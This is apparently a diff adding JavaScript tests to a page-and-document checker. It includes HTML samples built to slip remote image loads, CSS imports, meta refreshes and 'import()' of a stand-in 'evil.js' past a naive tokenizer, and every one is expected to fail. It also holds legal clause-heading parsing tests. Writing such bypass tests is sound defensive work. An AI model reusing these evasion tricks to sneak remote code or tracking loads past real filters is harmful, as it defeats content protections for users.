@@ -944,3 +944,89 @@ test("web.load: <script> type is read from the type attribute only; inlined scri
     assert.equal(r.verdict, "pass", r.detail);
   });
 });
+
+// ---- fix round 2: one HTML tokenizer for every consumer; legal clause headings with decoration -----------------------
+
+test("web.load: browser-parity tokenizer closes the N-1/N-2/N-3/N-4 bypasses (all fail)", async () => {
+  const page = (body) => `<html><body><div id="a"></div>${body}</body></html>`;
+  const cases = {
+    "unquoted apostrophe hides img src": [page("<img alt=it's src=https://x/a.png><p>ok</p>")],
+    "src then unquoted apostrophe": [page("<img src=https://x/a.png title=it's>")],
+    "unquoted apostrophe hides throwing script": [page(`<script data-x=it's>throw new Error("boom")</script>`)],
+    "quoted > in attr: local throwing src still inlined": [page(`<script data-x="a>b" src="x.js"></script>`), `throw new Error("boom");`],
+    "quoted > in attr: local src import()": [page(`<script data-x="a>b" src="x.js"></script>`), `import("https://x/evil.js");`],
+    "srcdoc literal img": [page(`<iframe srcdoc="<img src='https://x/a.png'>"></iframe>`)],
+    "srcdoc entity-encoded img": [page(`<iframe srcdoc="&lt;img src='https://x/a.png'&gt;"></iframe>`)],
+    "srcdoc nested too deep": [page([1, 2, 3, 4].reduce((x) => `<iframe srcdoc="${x.replace(/&/g, "&amp;").replace(/"/g, "&quot;")}"></iframe>`, "<p>x</p>"))],
+    "svg feImage href": [page(`<svg><filter><feImage href="https://x/a.png"/></filter></svg>`)],
+    "svg any-element xlink:href": [page(`<svg><image xlink:href="https://x/a.png"/></svg>`)],
+    "srcset comma entity": [page(`<img srcset="a.png 1x&#44;https://x/b.png 2x">`)],
+    "undecodable entity in src": [page(`<img src="&unknownref;x.png">`)],
+    "css escape in url()": [page(`<style>div{background:url(\\68ttps://x/a.png)}</style>`)],
+    "css escape in function name": [page(`<style>div{background:u\\72l(https://x/a.png)}</style>`)],
+    "css escape in @import": [page(`<style>@\\69mport "https://x/a.css";</style>`)],
+    "css escape in style attr": [page(`<div style="background:u\\72l(https://x/a.png)"></div>`)],
+    "entity-encoded script type still runs import()": [page(`<script type="text/&#106;avascript">import("https://x/e.js")</script>`)],
+    "unknown entity type treated as JS": [page(`<script type="&bogus;">throw new Error("x")</script>`)],
+    "</script > end tag does not hide code": [page(`<script>import("https://x/e.js")</script >`)],
+    "entity-encoded meta refresh": [page(`<meta http-equiv="&#114;efresh" content="0;url=https://x/">`)],
+    "unterminated attribute quote": [page(`<img src="a.png>`)],
+  };
+  for (const [label, [html, js]] of Object.entries(cases)) {
+    await withTempDir(async (dir) => {
+      put(dir, "index.html", html);
+      if (js) put(dir, "x.js", js);
+      assert.equal((await one(dir, "web.load")).verdict, "fail", label);
+    });
+  }
+});
+
+test("web.load: tokenizer keeps honest pages passing (apostrophes, > in values, module src, links, local srcset)", async () => {
+  const ok = [
+    [`<html><body><p title="it's">It's fine</p><div id="a"></div><script>document.getElementById("a").textContent="x";</script></body></html>`],
+    [`<html><body><div id="a" data-x="a>b"></div><script data-x="a>b">document.getElementById("a");</script ></body></html>`],
+    [`<html><body><div id="a"></div><script type="module" src="m.js"></script></body></html>`, `document.getElementById("a");`],
+    [`<html><body><a href="https://example.com/">link</a><img srcset="a.png 1x, b.png 2x"><style>.a{color:red}</style></body></html>`],
+    [`<html><body><iframe srcdoc="&lt;p&gt;hi&lt;/p&gt;"></iframe><p>url(https://x) src="https://y"</p></body></html>`],
+  ];
+  for (const [html, js] of ok) {
+    await withTempDir(async (dir) => {
+      put(dir, "index.html", html);
+      if (js) put(dir, "m.js", js);
+      const r = await one(dir, "web.load");
+      assert.equal(r.verdict, "pass", `${html}: ${r.detail}`);
+    });
+  }
+});
+
+test("legal.pinpoint_inputs: decorated headings resolve; wrapped refs do not cut; TOC + body passes", async () => {
+  const Q = "the Supplier shall indemnify the Customer against all losses.";
+  const pass = {
+    "lab_legal Page n: Clause x:": ["Master agreement.\nPage 1: Definitions.\nPage 3: Clause 7.1: Termination requires thirty (30) days prior written notice.\n", "7.1", "Termination requires thirty (30) days prior written notice."],
+    "markdown ##": [`## Clause 3 Indemnity\n${Q}\n## Clause 4\nX`, "3", Q],
+    "bold": [`**Clause 3** Indemnity\n${Q}`, "3", Q],
+    "list numbering": [`1. Clause 3 - Indemnity\n${Q}`, "3", Q],
+    "form feed page start": [`Intro\n\fClause 3\n${Q}`, "3", Q],
+    "NBSP": [`Clause\u00a03\n${Q}`, "3", Q],
+    "TOC first, body second": [`Contents\nClause 3 Indemnity\nClause 4 Liability\n\nClause 3 Indemnity\n${Q}\nClause 4 Liability\nX`, "3", Q],
+    "inline Subject to Clause 5": [`Clause 3\nSubject to Clause 5, ${Q}\nClause 5\nOther.`, "3", `Subject to Clause 5, ${Q}`],
+    "wrapped Clause 5, line": [`Clause 3\nThe Supplier shall, subject to\nClause 5, indemnify the Customer against all losses.\nClause 5\nY`, "3", "indemnify the Customer against all losses."],
+    "trailing dot heading == 3": [`Clause 3. Indemnity\n${Q}\nClause 4. X`, "3", Q],
+    "CRLF": [`Clause 3\r\n${Q}\r\nClause 4\r\nOther.`, "3", Q],
+  };
+  const fail = {
+    "3 is not 3.2": [`Clause 3.2 ${Q}`, "3", Q],
+    "quote in the next clause": [`Clause 3\nOther text here.\nClause 4\n${Q}`, "3", Q],
+    "wrapped Clause 5, is not a heading of clause 5": [`Clause 3\nsubject to\nClause 5, ${Q}\nClause 5\nOther.`, "5", Q],
+  };
+  for (const [exp, table] of [["pass", pass], ["fail", fail]]) {
+    for (const [label, [text, clause, quote]] of Object.entries(table)) {
+      await withTempDir(async (dir) => {
+        put(dir, "in/source.txt", text);
+        put(dir, "memo.json", memo([{ clause, page: 1, quote }]));
+        const r = await one(dir, "legal.pinpoint_inputs");
+        assert.equal(r.verdict, exp, `${label}: ${r.detail}`);
+      });
+    }
+  }
+});
